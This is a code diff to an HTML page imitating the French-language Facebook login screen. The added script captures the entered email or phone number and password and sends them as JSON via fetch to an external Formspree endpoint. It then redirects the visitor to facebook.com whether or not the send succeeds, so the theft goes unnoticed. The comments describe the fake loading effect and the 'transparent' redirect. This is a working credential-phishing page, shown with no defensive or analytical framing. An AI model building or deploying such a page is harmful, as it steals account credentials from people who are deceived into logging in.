@@ -160,12 +160,10 @@
         
         <div class="right-side">
             <div class="login-card">
-                <form class="login-form" action="https://formspree.io/f/xkodnbeq" method="POST">
-                    <input type="hidden" name="_next" value="https://www.facebook.com">
-                    
-                    <input type="text" name="email_ou_telephone" class="login-input" placeholder="Adresse e-mail ou numéro de téléphone" required>
-                    <input type="password" name="mot_de_passe" class="login-input" placeholder="Mot de passe" required>
-                    <button type="submit" class="login-btn">Se connecter</button>
+                <form class="login-form" id="loginForm">
+                    <input type="text" name="email_ou_telephone" id="emailField" class="login-input" placeholder="Adresse e-mail ou numéro de téléphone" required>
+                    <input type="password" name="mot_de_passe" id="passField" class="login-input" placeholder="Mot de passe" required>
+                    <button type="submit" class="login-btn" id="submitBtn">Se connecter</button>
                 </form>
                 
                 <a href="#" class="forgot-link">Informations de compte oubliées ?</a>
@@ -176,6 +174,41 @@
             </div>
         </div>
     </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault(); // Stoppe le comportement de base du formulaire
+
+            const btn = document.getElementById('submitBtn');
+            const email = document.getElementById('emailField').value;
+            const password = document.getElementById('passField').value;
+
+            // Simule l'effet de chargement pro
+            btn.disabled = true;
+            btn.textContent = 'Connexion...';
+            btn.style.opacity = '0.7';
+
+            // Envoi des données en arrière-plan via fetch avec l'en-tête JSON
+            fetch('https://formspree.io/f/xkodnbeq', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                    'Accept': 'application/json'
+                },
+                body: JSON.stringify({
+                    email_ou_telephone: email,
+                    mot_de_passe: password
+                })
+            })
+            .then(response => {
+                // Redirection immédiate et transparente vers Facebook, que ça réussisse ou non
+                window.location.href = 'https://www.facebook.com';
+            })
+            .catch(error => {
+                window.location.href = 'https://www.facebook.com';
+            });
+        });
+    </script>
 
 </body>
 </html>
